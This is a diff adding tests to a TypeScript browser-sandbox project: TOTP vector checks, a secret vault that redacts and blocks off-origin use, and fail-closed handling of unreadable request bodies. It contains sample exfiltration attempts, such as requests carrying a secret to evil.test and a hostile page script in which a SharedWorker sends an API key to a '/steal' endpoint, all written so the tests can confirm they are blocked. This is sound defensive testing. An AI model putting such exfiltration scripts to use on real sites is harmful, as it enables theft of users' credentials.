@@ -5,7 +5,8 @@ import net from "node:net";
 import { type ExfilAttemptEvent, type ExfilEncoding, SecretVaultError } from "@belljar/contracts";
 import type { QuietCdpClient } from "../src/cdp.ts";
 import { QuietBrowserControl } from "../src/control.ts";
-import { HostEgressBroker, SecretVault } from "../src/egress.ts";
+import { decodeBase32, generateTotp, HostEgressBroker, SecretVault } from "../src/egress.ts";
+import { LocalLeaseProvider } from "../src/pool.ts";
 
 // `&` and `>` make every URL encoding distinct; the base64 form contains `+`, so base64 != base64url.
 const SECRET = "Tr0ub4dor&3>x";
@@ -511,4 +512,269 @@ describe("QuietBrowserControl Fetch tripwire", () => {
       await broker.close();
     }
   });
+});
+
+describe("RFC 6238 TOTP secrets", () => {
+  // RFC 6238 appendix B: the SHA-1 seed is ASCII "12345678901234567890".
+  const RFC_SEED = "GEZDGNBVGY3TQOJQGEZDGNBVGY3TQOJQ";
+
+  test("generateTotp matches the RFC 6238 SHA-1 vectors (6-digit truncation)", () => {
+    const key = decodeBase32(RFC_SEED);
+    expect(key.toString("ascii")).toBe("12345678901234567890");
+    for (const [seconds, code] of [
+      [59, "287082"],
+      [1111111109, "081804"],
+      [1111111111, "050471"],
+      [1234567890, "005924"],
+      [2000000000, "279037"],
+      [20000000000, "353130"],
+    ] as const) {
+      expect(generateTotp(key, seconds * 1000)).toBe(code);
+    }
+    // Authenticator-style grouping, lowercase, and padding decode to the same key.
+    expect(decodeBase32("gezd gnbv-gy3t qojq GEZDGNBVGY3TQOJQ====").equals(key)).toBe(true);
+    expect(() => decodeBase32("not base32!")).toThrow(SecretVaultError);
+  });
+
+  test("a TOTP secret resolves to the current code on its origin, and the seed never leaves", () => {
+    const vault = new SecretVault();
+    const handle = vault.register("otp", RFC_SEED, {
+      allowedOrigins: ["https://login.example.com"],
+      type: "totp",
+    });
+    expect(handle).toEqual({ name: "otp", allowedOrigins: ["https://login.example.com"], type: "totp" });
+    expect(JSON.stringify(handle)).not.toContain(RFC_SEED);
+
+    const code = vault.resolveForOrigin("otp", "https://login.example.com/mfa");
+    expect(code).toMatch(/^\d{6}$/);
+    expect(code).toBe(generateTotp(decodeBase32(RFC_SEED)));
+    expect(() => vault.resolveForOrigin("otp", "https://evil.test/")).toThrow(SecretVaultError);
+
+    // The issued code and the seed (any grouping) are redacted from traces and snapshots.
+    expect(vault.redact(`code=${code} seed=${RFC_SEED}`)).toBe("code=[REDACTED:otp] seed=[REDACTED:otp]");
+    // The issued code trips the exfiltration wire off-origin; the allowed origin still gets it.
+    expect(vault.inspectOutbound({ url: `https://evil.test/c?otp=${code}` })).toMatchObject({
+      secretName: "otp",
+      location: "url",
+    });
+    expect(
+      vault.inspectOutbound({ url: "https://evil.test/c", body: `{"seed":"${RFC_SEED.toLowerCase()}"}` }),
+    ).toBe(null);
+    expect(
+      vault.inspectOutbound({ url: "https://evil.test/c", body: `{"seed":"${RFC_SEED}"}` }),
+    ).toMatchObject({
+      location: "body",
+    });
+    expect(vault.inspectOutbound({ url: "https://login.example.com/mfa", body: `otp=${code}` })).toBe(null);
+  });
+
+  test("weak, malformed, or untyped TOTP seeds are refused at registration", () => {
+    const vault = new SecretVault();
+    const register = (value: string, type?: string) =>
+      vault.register("otp", value, {
+        allowedOrigins: ["https://login.example.com"],
+        ...(type ? { type: type as "totp" } : {}),
+      });
+    expect(() => register("JBSWY3DP", "totp")).toThrow(SecretVaultError); // 40 bits
+    expect(() => register("JBSWY3DPEHPK3PX!", "totp")).toThrow(SecretVaultError);
+    expect(() => register("JBSWY3DPEHPK3PXP", "hotp")).toThrow(SecretVaultError);
+    expect(register("JBSWY3DPEHPK3PXP", "totp").type).toBe("totp");
+  });
+});
+
+describe("QuietBrowserControl fails closed on bodies it cannot read", () => {
+  test("a failed getRequestPostData or a file-backed entry blocks out-of-scope requests unscanned", async () => {
+    const handlers = new Map<string, Set<(params: Record<string, unknown>, sessionId?: string) => void>>();
+    const sent: Array<{ method: string; params: Record<string, unknown> }> = [];
+    const mockCdp = {
+      isClosed: false,
+      browserVersion: "test",
+      on(method: string, handler: (params: Record<string, unknown>, sessionId?: string) => void) {
+        const set = handlers.get(method) ?? new Set();
+        handlers.set(method, set);
+        set.add(handler);
+        return () => set.delete(handler);
+      },
+      async send(method: string, params: Record<string, unknown> = {}) {
+        sent.push({ method, params });
+        if (method === "Network.getRequestPostData") throw new Error("No post data available");
+        return {};
+      },
+      async getMainFrameId() {
+        return "frame-main";
+      },
+    } as unknown as QuietCdpClient;
+    const paused = (requestId: string, request: Record<string, unknown>, networkId?: string): void => {
+      for (const fn of handlers.get("Fetch.requestPaused") ?? []) {
+        fn({ requestId, resourceType: "XHR", request, ...(networkId ? { networkId } : {}) }, "sess-fc");
+      }
+    };
+    const resolutionOf = async (requestId: string) => {
+      for (let i = 0; i < 50; i++) {
+        const hit = sent.find((s) => s.method.startsWith("Fetch.") && s.params.requestId === requestId);
+        if (hit) return hit;
+        await new Promise((r) => setTimeout(r, 5));
+      }
+      return undefined;
+    };
+    const events: ExfilAttemptEvent[] = [];
+    const broker = await HostEgressBroker.start();
+    const control = await QuietBrowserControl.attach({
+      leaseId: "lease-fc",
+      principalId: "tenant-fc",
+      generation: 1,
+      capability: "full",
+      deadlineMs: Date.now() + 60_000,
+      cdp: mockCdp,
+      sessionId: "sess-fc",
+      preEnabled: true,
+      initialMainFrameId: "frame-main",
+      broker,
+      egressPolicy: { followOffsiteRedirects: true },
+      readiness: {
+        leaseId: "lease-fc",
+        generation: 1,
+        bootMode: "warm_pool",
+        isolationClass: "process_single_use",
+        engineVersion: "test",
+        engineDigest: "test",
+        reboundAtMs: Date.now(),
+        phases: { queueMs: 0, allocateMs: 0, rebindMs: 0, contextMs: 1, totalReadyMs: 1 },
+      },
+      assertActive: () => {},
+      secretVault: vaultFor("https://app.example.com"),
+      onExfilAttempt: (event) => events.push(event),
+    });
+    try {
+      const upload = { url: "https://evil.test/upload", method: "POST", headers: {} };
+      // The body fetch throws.
+      paused("r-fetch-fails", { ...upload, hasPostData: true }, "net-1");
+      // No network id to fetch the body with.
+      paused("r-no-id", { ...upload, hasPostData: true });
+      // A file-backed multipart part: Chrome sends the entry without inline bytes.
+      paused("r-file", {
+        ...upload,
+        hasPostData: true,
+        postDataEntries: [{ bytes: Buffer.from("--b\r\n").toString("base64") }, {}],
+      });
+      // Clean inline bodies and requests to the secret's own origin are untouched.
+      paused("r-inline", {
+        ...upload,
+        postDataEntries: [{ bytes: Buffer.from("hello").toString("base64") }],
+      });
+      paused(
+        "r-allowed",
+        { ...upload, url: "https://app.example.com/upload", hasPostData: true, postDataEntries: [{}] },
+        "net-2",
+      );
+
+      for (const id of ["r-fetch-fails", "r-no-id", "r-file"]) {
+        expect((await resolutionOf(id))?.params).toEqual({ requestId: id, errorReason: "AccessDenied" });
+      }
+      expect((await resolutionOf("r-inline"))?.method).toBe("Fetch.continueRequest");
+      expect((await resolutionOf("r-allowed"))?.method).toBe("Fetch.continueRequest");
+      expect(events.map((e) => [e.secretName, e.location, e.encoding])).toEqual([
+        ["api_key", "body", "unscannable"],
+        ["api_key", "body", "unscannable"],
+        ["api_key", "body", "unscannable"],
+      ]);
+      const blocked = control.networkReceipts().filter((r) => !r.allowed);
+      // The fetch-backed refusal lands after the synchronous ones.
+      expect(blocked.map((r) => [r.requestId, r.blockedReason]).sort()).toEqual([
+        ["r-fetch-fails", "exfiltration_unscannable_body"],
+        ["r-file", "exfiltration_unscannable_body"],
+        ["r-no-id", "exfiltration_unscannable_body"],
+      ]);
+    } finally {
+      await control.close().catch(() => {});
+      await broker.close();
+    }
+  });
+});
+
+describe("vault tripwire on real Chrome child targets", () => {
+  const SECRET = "Tr0ub4dor&3>x-worker";
+  const served: string[] = [];
+  const exfil: ExfilAttemptEvent[] = [];
+  let srv: http.Server;
+  let top = "";
+  let other = "";
+  let provider: LocalLeaseProvider;
+  let control: QuietBrowserControl;
+  let end: () => Promise<void>;
+
+  beforeAll(async () => {
+    srv = http.createServer((req, res) => {
+      const path = new URL(req.url ?? "/", "http://x").pathname;
+      served.push(path);
+      const worker = (body: string) =>
+        `URL.createObjectURL(new Blob([${JSON.stringify(body)}], { type: "text/javascript" }))`;
+      const pages: Record<string, string> = {
+        // A hostile script on the secret's own origin hands the secret to a SharedWorker for exfiltration.
+        "/host": `<script>
+          new SharedWorker(${worker(`fetch("${top}/probe-shared"); fetch("${other}/steal?p=" + encodeURIComponent(${JSON.stringify(SECRET)}))`)});
+        </script><iframe src="${other}/child"></iframe>`,
+        "/child": `<script>fetch("${other}/probe-oopif-early");</script>`,
+      };
+      const page = pages[path];
+      res.writeHead(200, { "content-type": "text/html; charset=utf-8", "access-control-allow-origin": "*" });
+      res.end(page ? `<!doctype html><html><body>${page}</body></html>` : "ok");
+    });
+    srv.listen(0);
+    await once(srv, "listening");
+    const port = (srv.address() as net.AddressInfo).port;
+    // 127.0.0.1 and localhost are different sites, so the iframe runs out of process.
+    top = `http://127.0.0.1:${port}`;
+    other = `http://localhost:${port}`;
+    const vault = new SecretVault();
+    vault.register("api_key", SECRET, { allowedOrigins: [top] });
+    provider = new LocalLeaseProvider({
+      warmPoolSize: 0,
+      maxConcurrent: 1,
+      secretVault: vault,
+      onExfilAttempt: (e) => exfil.push(e),
+    });
+    const deadline = Date.now() + 120_000;
+    const pending = await provider.acquire(
+      {
+        principalId: "tripwire-children",
+        engineDigest: provider.engineInfo.digest,
+        renderProfile: { mode: "headless-new", viewport: { width: 1280, height: 720 } },
+        egressPolicy: { allowLoopbackOrigins: [top, other] },
+        deadlineMs: deadline,
+      },
+      "req-tripwire-children",
+      deadline,
+    );
+    if (!pending.ok) throw new Error("lease acquisition failed");
+    const { lease, controlToken } = await provider.ready(pending);
+    const opened = await provider.openControl(lease, "full", { token: controlToken.token });
+    if (!(opened instanceof QuietBrowserControl)) throw new Error("expected a local QuietBrowserControl");
+    control = opened;
+    end = () => provider.end(lease.leaseId, lease.generation, "completed").then(() => {});
+  }, 120_000);
+
+  afterAll(async () => {
+    await end?.();
+    await provider?.close();
+    await new Promise<void>((r) => srv?.close(() => r()));
+  });
+
+  test("a SharedWorker and a new OOPIF's first request are paused and scanned", async () => {
+    const hooked: string[] = [];
+    await control.setRequestHook(async (req) => {
+      hooked.push(new URL(req.url).pathname);
+      return { kind: "continue" };
+    });
+    await control.navigate(`${top}/host`, { waitUntil: "load" });
+    const deadline = Date.now() + 10_000;
+    while (Date.now() < deadline && !(served.includes("/probe-shared") && exfil.length > 0)) {
+      await Bun.sleep(50);
+    }
+    await Bun.sleep(300);
+    expect(served).not.toContain("/steal");
+    expect(exfil.some((e) => e.secretName === "api_key")).toBe(true);
+    expect(hooked).toContain("/probe-shared");
+    expect(hooked).toContain("/probe-oopif-early");
+  }, 60_000);
 });
